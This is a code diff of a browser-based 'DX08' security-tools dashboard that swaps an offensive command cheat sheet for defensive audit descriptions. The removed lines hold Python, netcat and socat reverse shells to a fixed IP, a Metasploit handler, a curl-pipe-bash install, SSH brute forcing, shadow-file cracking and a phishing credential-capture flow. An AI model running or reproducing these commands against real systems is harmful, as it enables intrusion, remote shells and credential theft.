-        <div>CORE: <span>ONLINE</span> &nbsp;|&nbsp; ARSENAL: <span id="toolCount">16 MODULES</span> &nbsp;|&nbsp; CPU: <span id="cpuUsage">18%</span> &nbsp;|&nbsp; RAM: <span id="ramUsage">4.2GB / 16GB</span></div>
-        <div>NODE: <span>DX08-KALI</span> &nbsp;|&nbsp; LATENCY: <span id="pingVal">14ms</span></div>
+    <footer class="footer mono">
+        <div>Core: <b>ONLINE</b> · Modules: <b id="toolCount">16</b> · CPU: <b id="cpuUsage">18%</b></div>
+        <div>Node: <b>DX08-LAB</b> · RTT: <b id="pingVal">14ms</b></div>
     </footer>
 
     <script>
@@ -619,7 +469,7 @@
         let lastGeocodeKey = '';
         let lastGeocodeLabel = '';
 
-        function playTone(freq, type, duration, vol = 0.05) {
+        function playTone(freq, type, duration, vol = 0.03) {
             if (!audioEnabled) return;
             try {
                 if (!audioCtx) audioCtx = new AudioContext();
@@ -633,102 +483,106 @@
                 gain.connect(audioCtx.destination);
                 osc.start();
                 osc.stop(audioCtx.currentTime + duration);
-            } catch (e) {}
+            } catch (_) {}
         }
 
-        function playBlip() { playTone(1200, 'sine', 0.04, 0.03); }
-        function playClick() { playTone(800, 'triangle', 0.02, 0.02); }
-        function playExec() { playTone(440, 'sawtooth', 0.1, 0.04); }
+        function playBlip() { playTone(980, 'sine', 0.04, 0.02); }
+        function playClick() { playTone(720, 'triangle', 0.02, 0.015); }
+        function playExec() { playTone(520, 'sine', 0.07, 0.025); }
 
         function toggleAudio() {
             audioEnabled = !audioEnabled;
-            document.getElementById('soundBtn').innerText = audioEnabled ? "AUDIO: [ON]" : "AUDIO: [MUTED]";
+            document.getElementById('soundBtn').textContent = audioEnabled ? 'Audio On' : 'Audio Off';
+        }
+
+        function toggleDrawer() {
+            document.getElementById('sidebarDrawer').classList.toggle('open');
         }
 
         const toolMeta = {
             0:  { risk: 'MED',  tag: 'AI-CORE' },
-            1:  { risk: 'CRIT', tag: 'C2 / EXPLOIT' },
-            2:  { risk: 'CRIT', tag: 'DB / INJECT' },
-            3:  { risk: 'HIGH', tag: 'PHISH / WEB' },
-            4:  { risk: 'HIGH', tag: 'AUTH / BRUTE' },
-            5:  { risk: 'MED',  tag: 'HASH / CPU' },
-            6:  { risk: 'HIGH', tag: 'HASH / GPU' },
-            7:  { risk: 'CRIT', tag: 'SHELL / PY' },
-            8:  { risk: 'HIGH', tag: 'SOCKET / NC' },
-            9:  { risk: 'HIGH', tag: 'TLS / TUNNEL' },
-            10: { risk: 'MED',  tag: 'PORT / SYN' },
-            11: { risk: 'MED',  tag: 'PROXY / WEB' },
-            12: { risk: 'MED',  tag: 'DIR / ENUM' },
-            13: { risk: 'MED',  tag: 'PCAP / NET' },
-            14: { risk: 'MED',  tag: 'WEB / SCAN' },
-            15: { risk: 'CRIT', tag: 'PRIVESC / LIN' }
+            1:  { risk: 'CRIT', tag: 'RESPONSE LAB' },
+            2:  { risk: 'CRIT', tag: 'DB HARDENING' },
+            3:  { risk: 'HIGH', tag: 'AUTH HYGIENE' },
+            4:  { risk: 'HIGH', tag: 'RATE LIMIT' },
+            5:  { risk: 'MED',  tag: 'CRYPTO CHECK' },
+            6:  { risk: 'HIGH', tag: 'BENCHMARK' },
+            7:  { risk: 'CRIT', tag: 'SANDBOX' },
+            8:  { risk: 'HIGH', tag: 'EGRESS FLOW' },
+            9:  { risk: 'HIGH', tag: 'TLS POSTURE' },
+            10: { risk: 'MED',  tag: 'INVENTORY' },
+            11: { risk: 'MED',  tag: 'PROXY AUDIT' },
+            12: { risk: 'MED',  tag: 'ROUTE CHECK' },
+            13: { risk: 'MED',  tag: 'PCAP REVIEW' },
+            14: { risk: 'MED',  tag: 'HEADER SCAN' },
+            15: { risk: 'CRIT', tag: 'HOST BASELINE' }
         };
 
         const arsenal = [
-            { id: 0, theater: 'red', code: "AI", color: "#00f2ff", category: "AUTONOMOUS INTELLIGENCE HUB", filter: "ALL", name: "00. DX08 Neural AI Knowledge Core",
-              setup: "# [INSTALLATION: DX08 Core & Dependencies]\nsudo apt update && sudo apt install -y python3-pip python3-venv git curl\npython3 -m venv dx08_env && source dx08_env/bin/activate\npip install --upgrade pip requests termcolor\ncurl -fsSL https://get.darkcyber.local/install.sh | bash",
-              exploit: "# Run AI Knowledge Core Surface Audit\npython3 dx08_query.py --target \"enterprise-target.local\" --audit\n[+] Neural attack graph mapped.\n[+] Recommended Vector: Web Application Audit",
-              impact: "# Exporting AI analysis summary\n./dx08_ai --report-generate --output ./audit_summary.json\n[STATUS] Autonomous audit complete." },
-            { id: 1, theater: 'red', code: "MSF", color: "#ff2a51", category: "[RED-TEAM ATTACK MATRIX]", filter: "EXPLOIT", name: "01. Metasploit C2 & Attack Analysis",
-              setup: "# [INSTALLATION: Metasploit Framework on Kali / Debian]\nsudo apt update\nsudo apt install -y metasploit-framework postgresql\nsudo systemctl enable --now postgresql\nsudo msfdb init\nmsfdb status",
-              exploit: "# Start Framework Console & Multi Handler\nmsfconsole -q\nuse exploit/multi/handler\nset PAYLOAD windows/x64/meterpreter/reverse_tcp\nset LHOST 0.0.0.0\nset LPORT 4444\nexploit -j -z",
-              impact: "# Active Meterpreter Post Commands\nsessions -i 1\nmeterpreter > sysinfo\nmeterpreter > getuid" },
-            { id: 2, theater: 'black', code: "SQL", color: "#ff9100", category: "EXPLOITATION & DATABASE TAKEOVER", filter: "EXPLOIT", name: "02. Sqlmap DB Takeover Guide",
-              setup: "# [INSTALLATION: Sqlmap on Kali / Debian]\nsudo apt update && sudo apt install -y sqlmap python3\ngit clone --depth 1 https://github.com/sqlmapproject/sqlmap.git sqlmap-dev\ncd sqlmap-dev && python3 sqlmap.py --version",
-              exploit: "# Database Enumeration\nsqlmap -u \"https://target.local/item.php?id=1\" --batch --dbs\nsqlmap -u \"https://target.local/item.php?id=1\" -D webapp --tables",
-              impact: "# Privilege Verification\nsqlmap -u \"https://target.local/item.php?id=1\" --is-dba --current-user" },
-            { id: 3, theater: 'black', code: "ZPH", color: "#d000ff", category: "CREDENTIAL HARVESTING & SOCIAL ENG", filter: "EXPLOIT", name: "03. Zphisher Social Engineering",
-              setup: "# [INSTALLATION: Zphisher Dependencies & Repository]\nsudo apt update && sudo apt install -y git curl php unzip openssh-client\ngit clone --depth=1 https://github.com/htr-tech/zphisher.git\ncd zphisher && chmod +x zphisher.sh && bash zphisher.sh",
-              exploit: "# Launch Tunnel Listener\n[+] Starting PHP Server on port 8080...\n[+] Launching Cloudflared Secure Tunnel...\n[+] Generated URL: https://auth-verify.trycloudflare.com",
-              impact: "# Captured Authentication Monitor\n[+] Target Connected: 192.168.1.104\n[+] Account: admin@target.local\n[STATUS] Session logged to .server/www/usernames.txt" },
-            { id: 4, theater: 'black', code: "HYD", color: "#ffea00", category: "CREDENTIAL HARVESTING & SOCIAL ENG", filter: "CRACK", name: "04. THC Hydra Bruteforce Matrix",
-              setup: "# [INSTALLATION: THC-Hydra & Wordlists]\nsudo apt update && sudo apt install -y hydra hydra-gtk wordlists\nsudo gzip -d /usr/share/wordlists/rockyou.txt.gz 2>/dev/null || true\nhydra -h | head -n 5",
-              exploit: "# SSH Password Verification\nhydra -L users.txt -P /usr/share/wordlists/rockyou.txt ssh://10.10.10.25 -t 16 -f -V",
-              impact: "# Recovered Credentials Testing\n[22][ssh] host: 10.10.10.25 login: admin password: Password123\nssh admin@10.10.10.25" },
-            { id: 5, theater: 'black', code: "JOHN", color: "#00f2ff", category: "HASH CRACKING DIVISION", filter: "CRACK", name: "05. John the Ripper Hash Guide",
-              setup: "# [INSTALLATION: John the Ripper (Jumbo Edition)]\nsudo apt update\nsudo apt install -y john libssl-dev yasm libgmp-dev\njohn --version",
-              exploit: "# Unshadowing & Cracking\nsudo unshadow /etc/passwd /etc/shadow > /tmp/unshadowed.txt\njohn --wordlist=/usr/share/wordlists/rockyou.txt --rules /tmp/unshadowed.txt",
-              impact: "# View Recovered Plaintext\njohn --show /tmp/unshadowed.txt" },
-            { id: 6, theater: 'black', code: "HASH", color: "#ff5252", category: "HASH CRACKING DIVISION", filter: "CRACK", name: "06. Hashcat GPU Performance",
-              setup: "# [INSTALLATION: Hashcat & OpenCL/CUDA Drivers]\nsudo apt update\nsudo apt install -y hashcat ocl-icd-libopencl1 opencl-headers\nhashcat -I",
-              exploit: "# Fast GPU NTLM Cracking (Mode 1000)\nhashcat -m 1000 -a 0 hashes.ntlm /usr/share/wordlists/rockyou.txt -O -w 3",
-              impact: "# Display Cracked Plaintext Hashes\nhashcat -m 1000 --show hashes.ntlm" },
-            { id: 7, theater: 'red', code: "PY", color: "#00ff66", category: "PERSISTENCE & LATERAL MOVEMENT", filter: "LATERAL", name: "07. Python Reverse Shell Evasion",
-              setup: "# [INSTALLATION: Python3 & Networking Libraries]\nsudo apt update\nsudo apt install -y python3 python3-pip net-tools iproute2\npython3 --version",
-              exploit: "# Execution Routine via Python\npython3 -c 'import socket,subprocess,os;s=socket.socket(socket.AF_INET,socket.SOCK_STREAM);s.connect((\"10.10.14.2\",9001));os.dup2(s.fileno(),0);os.dup2(s.fileno(),1);os.dup2(s.fileno(),2);subprocess.call([\"/bin/bash\",\"-i\"])'",
-              impact: "# TTY Spawn & Shell Stabilization\npython3 -c 'import pty; pty.spawn(\"/bin/bash\")'\nexport TERM=xterm" },
-            { id: 8, theater: 'red', code: "NC", color: "#3d8bff", category: "PERSISTENCE & LATERAL MOVEMENT", filter: "LATERAL", name: "08. Netcat Listener Tactics",
-              setup: "# [INSTALLATION: Netcat Traditional & OpenBSD]\nsudo apt update\nsudo apt install -y netcat-traditional netcat-openbsd\nsudo update-alternatives --set nc /bin/nc.traditional",
-              exploit: "# Start Interactive Inbound Listener\nnc -nlvp 9001\n# Target Connect Back\nrm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/sh -i 2>&1 | nc 10.10.14.2 9001 > /tmp/f",
-              impact: "# File Transfer Over Raw Sockets\n# On Receiver: nc -nlvp 4445 > received.tar.gz\n# On Sender  : nc 10.10.14.2 4445 < backup.tar.gz" },
-            { id: 9, theater: 'red', code: "SOC", color: "#b026ff", category: "PERSISTENCE & LATERAL MOVEMENT", filter: "LATERAL", name: "09. Socat Encrypted Tunneling",
-              setup: "# [INSTALLATION: Socat & OpenSSL]\nsudo apt update\nsudo apt install -y socat openssl\nwhich socat",
-              exploit: "# Generate SSL Certificate & Start Encrypted Listener\nopenssl req -newkey rsa:2048 -nodes -keyout socat.key -x509 -days 365 -out socat.crt\ncat socat.key socat.crt > socat.pem\nsocat OPENSSL-LISTEN:443,cert=socat.pem,verify=0 FILE:`tty`,raw,echo=0",
-              impact: "# Encrypted Reverse Connection\nsocat OPENSSL:10.10.14.2:443,verify=0 EXEC:\"/bin/bash\",pty,stderr,setsid,sigint,sane" },
-            { id: 10, theater: 'red', code: "NMAP", color: "#00f2ff", category: "NETWORK RECONNAISSANCE", filter: "RECON", name: "10. Nmap Stealth Recon Engine",
-              setup: "# [INSTALLATION: Nmap & NSE Script Database]\nsudo apt update\nsudo apt install -y nmap ndiff\nsudo nmap --script-updatedb\nnmap --version",
-              exploit: "# Stealth SYN Scan with OS & Service Discovery\nsudo nmap -sS -sV -sC -p- -T4 --min-rate 1000 10.10.10.50 -oA initial_recon",
-              impact: "# Vulnerability Script Audit\nnmap -p 80,443 --script=vuln 10.10.10.50" },
-            { id: 11, theater: 'white', code: "BURP", color: "#ff8400", category: "WEB APPLICATION TESTING", filter: "EXPLOIT", name: "11. Burp Suite Professional Flow",
-              setup: "# [INSTALLATION: Burp Suite Community & OpenJDK]\nsudo apt update\nsudo apt install -y default-jdk burpsuite\njava -version",
-              exploit: "# Configure Proxy & Certificate Trust\ncurl -s -x http://127.0.0.1:8080 http://burp/cert -o /tmp/burp.der\nopenssl x509 -inform DER -in /tmp/burp.der -out /tmp/burp.crt\nsudo cp /tmp/burp.crt /usr/local/share/ca-certificates/ && sudo update-ca-certificates",
-              impact: "# Web Vulnerability Testing\n[STATUS] Burp Proxy active on 127.0.0.1:8080\n[STATUS] Intercepting HTTP/HTTPS traffic." },
-            { id: 12, theater: 'white', code: "GOB", color: "#aaff00", category: "WEB APPLICATION TESTING", filter: "RECON", name: "12. Gobuster Directory Enumeration",
-              setup: "# [INSTALLATION: Gobuster & DirBuster Wordlists]\nsudo apt update\nsudo apt install -y gobuster seclists dirb\ngobuster version",
-              exploit: "# Directory & File Discovery\ngobuster dir -u https://target.local -w /usr/share/wordlists/dirbuster/directory-list-2.3-medium.txt -x php,html,txt,json -t 30 -k",
-              impact: "# Subdomain DNS Fuzzing\ngobuster dns -d target.local -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-5000.txt -t 20" },
-            { id: 13, theater: 'white', code: "WIRE", color: "#38b6ff", category: "PACKET CAPTURE & FORENSICS", filter: "RECON", name: "13. Wireshark Network Forensics",
-              setup: "# [INSTALLATION: Wireshark & TShark CLI]\nsudo apt update\nsudo DEBIAN_FRONTEND=noninteractive apt install -y wireshark tshark\nsudo usermod -aG wireshark $USER",
-              exploit: "# Headless Interface Traffic Capture\nsudo tshark -i eth0 -f \"tcp port 80 or tcp port 443\" -w /tmp/target_traffic.pcap",
-              impact: "# Packet Parsing & Object Extraction\ntshark -r /tmp/target_traffic.pcap -Y \"http.request.method == POST\" -T fields -e http.file_data" },
-            { id: 14, theater: 'white', code: "NIK", color: "#c77dff", category: "WEB APPLICATION TESTING", filter: "RECON", name: "14. Nikto Web Vulnerability Scanner",
-              setup: "# [INSTALLATION: Nikto Scanner & SSL Plugins]\nsudo apt update\nsudo apt install -y nikto libnet-ssleay-perl\nnikto -update",
-              exploit: "# Comprehensive Web Server Audit\nnikto -h https://target.local -output /tmp/nikto_scan.html",
-              impact: "# WAF Evasion Parameters\nnikto -h https://target.local -evasion 1,2 -Tuning 1,2,3" },
-            { id: 15, theater: 'red', code: "PEAS", color: "#ff3b81", category: "PRIVILEGE ESCALATION", filter: "LATERAL", name: "15. LinPEAS Privilege Escalator",
-              setup: "# [INSTALLATION: LinPEAS Binary & Script Suite]\nsudo apt update && sudo apt install -y curl\nmkdir -p ~/tools/peass && cd ~/tools/peass\ncurl -L https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh -o linpeas.sh\nchmod +x linpeas.sh",
-              exploit: "# Execution for SUID & Sudo Misconfigurations\n./linpeas.sh -a -q > /tmp/linpeas_report.txt",
-              impact: "# Review High Probability Vectors (Red/Yellow)\ngrep -i \"[+]\" /tmp/linpeas_report.txt | head -n 20" }
+            { id: 0, theater: 'red', code: 'AI', category: 'Intelligence', filter: 'ALL', name: '00. DX08 Neural AI Knowledge Core',
+              setup: '# Isolated telemetry baseline and read-only policy checks.',
+              exploit: '# Correlate asset dependencies and drift signals.',
+              impact: '# Export sanitized JSON findings for triage.' },
+            { id: 1, theater: 'red', code: 'MSF', category: 'Detection & Response', filter: 'EXPLOIT', name: '01. Metasploit Response & Validation',
+              setup: '# Prepare segmented lab network and SIEM ingestion.',
+              exploit: '# Validate alert coverage with controlled lab fixtures.',
+              impact: '# Measure containment SLA and false-positive rate.' },
+            { id: 2, theater: 'black', code: 'SQL', category: 'Data Protection', filter: 'EXPLOIT', name: '02. Sqlmap Query Hardening Audit',
+              setup: '# Enforce parameterized queries and DB query logs.',
+              exploit: '# Audit least-privilege roles and WAF rule sets.',
+              impact: '# Confirm schema isolation and audit trail integrity.' },
+            { id: 3, theater: 'black', code: 'ZPH', category: 'Identity Hygiene', filter: 'EXPLOIT', name: '03. Zphisher Domain & MFA Review',
+              setup: '# Require phishing-resistant MFA and DMARC alignment.',
+              exploit: '# Monitor lookalike domains and token lifetimes.',
+              impact: '# Track reporting ratio and sign-in anomalies.' },
+            { id: 4, theater: 'black', code: 'HYD', category: 'Identity Hygiene', filter: 'CRACK', name: '04. THC Hydra Auth Throttling Check',
+              setup: '# Enable exponential backoff and gateway alerts.',
+              exploit: '# Review failed-auth velocity across SSH/SSO edges.',
+              impact: '# Balance lockout protection with availability.' },
+            { id: 5, theater: 'black', code: 'JOHN', category: 'Cryptography', filter: 'CRACK', name: '05. John Credential Policy Audit',
+              setup: '# Verify Argon2id/bcrypt parameters in test stores.',
+              exploit: '# Flag legacy unsalted or weak digest fixtures.',
+              impact: '# Rotate non-prod secrets and update policy.' },
+            { id: 6, theater: 'black', code: 'HASH', category: 'Cryptography', filter: 'CRACK', name: '06. Hashcat Cost Benchmark',
+              setup: '# Load synthetic policy profiles in lab.',
+              exploit: '# Benchmark KDF cost factors against latency budgets.',
+              impact: '# Record approved cryptographic defaults.' },
+            { id: 7, theater: 'red', code: 'PY', category: 'Runtime Isolation', filter: 'LATERAL', name: '07. Python Sandbox Telemetry',
+              setup: '# Enable seccomp, namespaces, and read-only mounts.',
+              exploit: '# Inspect unexpected subprocess lineage events.',
+              impact: '# Tighten container egress and drift rules.' },
+            { id: 8, theater: 'red', code: 'NC', category: 'Runtime Isolation', filter: 'LATERAL', name: '08. Netcat Egress Flow Review',
+              setup: '# Capture flow metadata on isolated bridge.',
+              exploit: '# Detect unapproved outbound ports and intervals.',
+              impact: '# Refine firewall allowlists and alerts.' },
+            { id: 9, theater: 'red', code: 'SOC', category: 'Runtime Isolation', filter: 'LATERAL', name: '09. Socat TLS Channel Check',
+              setup: '# Enforce TLS 1.3 and cert expiry monitoring.',
+              exploit: '# Audit internal CA trust and cipher suites.',
+              impact: '# Automate rotation before cert drift.' },
+            { id: 10, theater: 'red', code: 'NMAP', category: 'Network Posture', filter: 'RECON', name: '10. Nmap Exposure Inventory',
+              setup: '# Scope authorized lab CIDRs and ownership tags.',
+              exploit: '# Map exposed services against patch baselines.',
+              impact: '# Prioritize remediation by reachable risk.' },
+            { id: 11, theater: 'white', code: 'BURP', category: 'Web Security', filter: 'EXPLOIT', name: '11. Burp Proxy Header Audit',
+              setup: '# Trust local lab CA inside staging browser only.',
+              exploit: '# Verify CSP, SameSite cookies, and CORS rules.',
+              impact: '# Attach QA regression checklist to release.' },
+            { id: 12, theater: 'white', code: 'GOB', category: 'Web Security', filter: 'RECON', name: '12. Gobuster Route Access Check',
+              setup: '# Provide staging routes and authz matrix.',
+              exploit: '# Confirm admin/debug paths deny unauthorized access.',
+              impact: '# Strip debug artifacts from production builds.' },
+            { id: 13, theater: 'white', code: 'WIRE', category: 'Forensics', filter: 'RECON', name: '13. Wireshark Packet Baseline',
+              setup: '# Filter captures to authorized lab VLANs.',
+              exploit: '# Review DNS anomalies, retransmits, and handshakes.',
+              impact: '# Archive redacted notes for postmortem.' },
+            { id: 14, theater: 'white', code: 'NIK', category: 'Web Security', filter: 'RECON', name: '14. Nikto Config Baseline',
+              setup: '# Target staging endpoint with rate limits.',
+              exploit: '# Verify banner hygiene and TLS headers.',
+              impact: '# Track hardening diff in change ticket.' },
+            { id: 15, theater: 'red', code: 'PEAS', category: 'Host Hardening', filter: 'LATERAL', name: '15. LinPEAS Privilege Baseline',
+              setup: '# Snapshot VM before read-only host audit.',
+              exploit: '# Review sudoers, capabilities, and kernel patches.',
+              impact: '# Apply minimal-privilege base image.' }
         ];
 
         function setTheater(theater) {
@@ -762,17 +616,21 @@
 
             const card = document.createElement('div');
             card.className = 'tool-card' + (tool.id === selectedToolId ? ' active' : '');
-            card.onclick = () => { playBlip(); selectTool(tool.id); };
+            card.onclick = () => {
+                playBlip();
+                selectTool(tool.id);
+                if (window.innerWidth <= 1080) document.getElementById('sidebarDrawer').classList.remove('open');
+            };
 
             card.innerHTML = `
-                <div class="tool-badge" style="color:${tool.color};border-color:${tool.color}">${tool.code}</div>
-                <div class="tool-main">
-                    <div class="tool-top">
-                        <div class="tool-title">${tool.name}</div>
-                        <button type="button" class="pin-btn ${isPinned ? 'pinned' : ''}" title="Pin module" onclick="togglePinTool(event, ${tool.id})">${isPinned ? '★' : '☆'}</button>
+                <div class="code-pill mono">${tool.code}</div>
+                <div class="tool-body">
+                    <div class="tool-head">
+                        <div class="tool-name">${tool.name}</div>
+                        <button type="button" class="pin-btn ${isPinned ? 'pinned' : ''}" onclick="togglePinTool(event, ${tool.id})">${isPinned ? 'PINNED' : 'PIN'}</button>
                     </div>
-                    <div class="tool-tags">
-                        <span class="risk-pill ${riskClass}">${meta.risk}</span>
+                    <div class="tool-sub">
+                        <span class="risk mono ${riskClass}">${meta.risk}</span>
                         <span>${meta.tag}</span>
                     </div>
                 </div>
@@ -783,7 +641,7 @@
         function renderTools(filterText = '') {
             const container = document.getElementById('toolListContainer');
             container.innerHTML = '';
-            document.getElementById('sidebarTheater').innerText = activeTheater.toUpperCase() + ' HAT';
+            document.getElementById('sidebarTheater').textContent = activeTheater.toUpperCase() + ' HAT';
 
             const q = filterText.trim().toLowerCase();
             const filtered = arsenal.filter(t => {
@@ -798,28 +656,28 @@
                 return matchesTheater && matchesFilter && matchesText;
             });
 
-            document.getElementById('toolCount').innerText = filtered.length + ' MODULES';
-            document.getElementById('sidebarShown').innerText = `${filtered.length} / ${arsenal.length}`;
+            document.getElementById('toolCount').textContent = String(filtered.length);
+            document.getElementById('sidebarShown').textContent = `${filtered.length} / ${arsenal.length}`;
 
             const pinned = filtered.filter(t => pinnedToolIds.has(t.id));
             if (pinned.length) {
-                const pinHeader = document.createElement('div');
-                pinHeader.className = 'section-tag';
-                pinHeader.innerText = 'PINNED ARSENAL';
-                container.appendChild(pinHeader);
-                pinned.forEach(tool => container.appendChild(createToolCard(tool)));
+                const h = document.createElement('div');
+                h.className = 'sec-label';
+                h.textContent = 'Pinned';
+                container.appendChild(h);
+                pinned.forEach(t => container.appendChild(createToolCard(t)));
             }
 
-            let lastCategory = '';
-            filtered.forEach(tool => {
-                if (tool.category !== lastCategory) {
-                    const catEl = document.createElement('div');
-                    catEl.className = 'section-tag';
-                    catEl.innerText = tool.category;
-                    container.appendChild(catEl);
-                    lastCategory = tool.category;
+            let lastCat = '';
+            filtered.forEach(t => {
+                if (t.category !== lastCat) {
+                    const h = document.createElement('div');
+                    h.className = 'sec-label';
+                    h.textContent = t.category;
+                    container.appendChild(h);
+                    lastCat = t.category;
                 }
-                container.appendChild(createToolCard(tool));
+                container.appendChild(createToolCard(t));
             });
 
             if (filtered.length && !filtered.some(t => t.id === selectedToolId)) {
@@ -831,24 +689,22 @@
         function selectTool(id) {
             selectedToolId = id;
             renderTools(document.getElementById('searchBox').value);
-            displayTerminalContent();
         }
 
         function switchPhase(phase) {
             playClick();
             currentPhase = phase;
-            document.querySelectorAll('.phase-tab').forEach(tab => tab.classList.toggle('active', tab.getAttribute('data-phase') === phase));
+            document.querySelectorAll('.tab').forEach(t => t.classList.toggle('active', t.dataset.phase === phase));
             displayTerminalContent();
         }
 
         function displayTerminalContent() {
             const tool = arsenal.find(t => t.id === selectedToolId) || arsenal[0];
-            document.getElementById('terminalHeader').innerHTML = '&gt;_ ' + tool.name.toUpperCase() + " // " + currentPhase.toUpperCase();
-            const rawContent = `[MODULE: ${tool.name}]\n[THEATER: ${activeTheater.toUpperCase()} HAT]\n[PHASE: ${currentPhase.toUpperCase()}]\n\n` + tool[currentPhase];
-            document.getElementById('terminalScreen').innerHTML = rawContent
-                .replace(/(#.+)/g, '<span class="cmd-comment">$1</span>')
-                .replace(/(\b(?:sudo|apt|systemctl|curl|git|chmod|mkdir|pip|gzip|update-alternatives|usermod|openssl|msfconsole|nmap|sqlmap|hydra|john|hashcat|python3|nc|socat|gobuster|tshark|nikto)\b)/g, '<span class="cmd-green">$1</span>')
-                .replace(/(\[.+?\])/g, '<span class="cmd-highlight">$1</span>');
+            document.getElementById('terminalHeader').textContent = `${tool.name} · ${currentPhase.toUpperCase()}`;
+            const raw = `[MODULE] ${tool.name}\n[THEATER] ${activeTheater.toUpperCase()} HAT\n[PHASE] ${currentPhase.toUpperCase()}\n\n${tool[currentPhase]}`;
+            document.getElementById('terminalScreen').innerHTML = raw
+                .replace(/(#.+)/g, '<span class="tok-comment">$1</span>')
+                .replace(/(\[.+?\])/g, '<span class="tok-tag">$1</span>');
         }
 
         function copyCurrentScript() {
@@ -856,61 +712,63 @@
             const tool = arsenal.find(t => t.id === selectedToolId);
             navigator.clipboard?.writeText(tool[currentPhase]);
             const btn = document.getElementById('copyBtn');
-            btn.innerText = "COPIED!";
-            setTimeout(() => (btn.innerText = "COPY SCRIPT"), 1500);
+            btn.textContent = 'Copied';
+            setTimeout(() => (btn.textContent = 'Copy'), 1200);
         }
 
         function exportAsBashScript() {
             playExec();
             const tool = arsenal.find(t => t.id === selectedToolId);
-            const blob = new Blob([`#!/usr/bin/env bash\n# Module: ${tool.name}\n\n${tool[currentPhase]}\n`], { type: 'text/x-shellscript' });
-            const link = document.createElement('a');
-            link.href = URL.createObjectURL(blob);
-            link.download = `${tool.code.toLowerCase()}_${currentPhase}.sh`;
-            link.click();
+            const blob = new Blob([`#!/usr/bin/env bash\n# ${tool.name}\n${tool[currentPhase]}\n`], { type: 'text/x-shellscript' });
+            const a = document.createElement('a');
+            a.href = URL.createObjectURL(blob);
+            a.download = `${tool.code.toLowerCase()}_${currentPhase}.sh`;
+            a.click();
         }
 
         function exportAsMarkdown() {
             playExec();
             const tool = arsenal.find(t => t.id === selectedToolId);
-            const blob = new Blob([`# ${tool.name}\n\n\`\`\`bash\n${tool[currentPhase]}\n\`\`\`\n`], { type: 'text/markdown' });
-            const link = document.createElement('a');
-            link.href = URL.createObjectURL(blob);
-            link.download = `${tool.code.toLowerCase()}_${currentPhase}.md`;
-            link.click();
+            const blob = new Blob([`# ${tool.name}\n\n\`\`\`text\n${tool[currentPhase]}\n\`\`\`\n`], { type: 'text/markdown' });
+            const a = document.createElement('a');
+            a.href = URL.createObjectURL(blob);
+            a.download = `${tool.code.toLowerCase()}_${currentPhase}.md`;
+            a.click();
         }
 
         function runSimulation() {
             playExec();
             const screen = document.getElementById('terminalScreen');
             const tool = arsenal.find(t => t.id === selectedToolId);
-            screen.innerHTML += `\n\n<span class='cmd-amber'>[INITIATING SIMULATION ENGINE...]</span>\n`;
-            const logs = [
-                "[+] Allocating virtual memory socket: DX08-KALI",
-                `[+] Theater locked: ${activeTheater.toUpperCase()} HAT`,
-                "[+] Executing sequence: " + tool.name,
-                "[STATUS] Response verified."
+            screen.innerHTML += `\n\n<span class="tok-warn">[SIM] Running baseline check for ${tool.code}...</span>\n`;
+            const lines = [
+                '[OK] Sandbox socket ready',
+                `[OK] Theater: ${activeTheater.toUpperCase()} HAT`,
+                '[OK] Telemetry check complete'
             ];
-            logs.forEach((log, idx) => setTimeout(() => {
+            lines.forEach((line, i) => setTimeout(() => {
                 playBlip();
-                screen.innerHTML += `<span class="cmd-green">${log}</span>\n`;
+                screen.innerHTML += `<span class="tok-ok">${line}</span>\n`;
                 screen.scrollTop = screen.scrollHeight;
-            }, (idx + 1) * 300));
+            }, (i + 1) * 260));
         }
 
         function setRadarControlsState(mode) {
             const lockBtn = document.getElementById('radarLockBtn');
             const stopBtn = document.getElementById('radarStopBtn');
+            const tag = document.getElementById('radarSignalTag');
             if (!lockBtn || !stopBtn) return;
 
             if (mode === 'scanning' || mode === 'locked') {
-                stopBtn.classList.remove('is-hidden');
-                lockBtn.classList.add('is-tracking');
+                stopBtn.classList.remove('hidden');
                 lockBtn.textContent = mode === 'locked' ? 'REFRESH LOCK' : 'SCANNING...';
+                tag.classList.add('live');
+                tag.textContent = 'LIVE';
             } else {
-                stopBtn.classList.add('is-hidden');
-                lockBtn.classList.remove('is-tracking');
+                stopBtn.classList.add('hidden');
                 lockBtn.textContent = 'LOCK / TRACK';
+                tag.classList.remove('live');
+                tag.textContent = 'IDLE';
             }
         }
 
@@ -929,24 +787,17 @@
 
             const seq = ++geocodeSeq;
             let label = lastGeocodeLabel || 'Coords only';
-
             try {
-                const res = await fetch(
-                    `https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=17`,
-                    { headers: { 'Accept': 'application/json' } }
-                );
+                const res = await fetch(`https://nominatim.openstreetmap.org/reverse?format=jsonv2&lat=${lat}&lon=${lon}&zoom=17`, { headers: { Accept: 'application/json' } });
                 if (res.ok) {
                     const data = await res.json();
                     const a = data.address || {};
-                    const parsed = [a.road || a.suburb || a.neighbourhood, a.city || a.county || a.state_district, a.state]
-                        .filter(Boolean).slice(0, 3).join(', ');
+                    const parsed = [a.road || a.suburb || a.neighbourhood, a.city || a.county || a.state_district, a.state].filter(Boolean).slice(0, 3).join(', ');
                     if (parsed) label = parsed;
                 }
             } catch (_) {
                 try {
-                    const fb = await fetch(
-                        `https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lon}&localityLanguage=en`
-                    );
+                    const fb = await fetch(`https://api.bigdatacloud.net/data/reverse-geocode-client?latitude=${lat}&longitude=${lon}&localityLanguage=en`);
                     if (fb.ok) {
                         const d = await fb.json();
                         const parsed = [d.locality || d.city, d.principalSubdivision, d.countryCode].filter(Boolean).join(', ');
@@ -954,7 +805,6 @@
                     }
                 } catch (_) {}
             }
-
             if (seq !== geocodeSeq) return lastGeocodeLabel || label;
             lastGeocodeKey = key;
             lastGeocodeLabel = label;
@@ -964,31 +814,23 @@
         function positionBlip(accuracy) {
             const blip = document.getElementById('radarBlip');
             const ring = document.getElementById('radarAccRing');
-            const radius = Math.max(11, Math.min(76, Math.round(accuracy / 5)));
-
-            blip.setAttribute('cx', '98');
-            blip.setAttribute('cy', '98');
+            const radius = Math.max(10, Math.min(72, Math.round(accuracy / 5)));
             blip.setAttribute('opacity', '1');
-            ring.setAttribute('cx', '98');
-            ring.setAttribute('cy', '98');
             ring.setAttribute('r', String(radius));
-            ring.setAttribute('opacity', '0.85');
+            ring.setAttribute('opacity', '0.8');
         }
 
         function requestLocationRadar() {
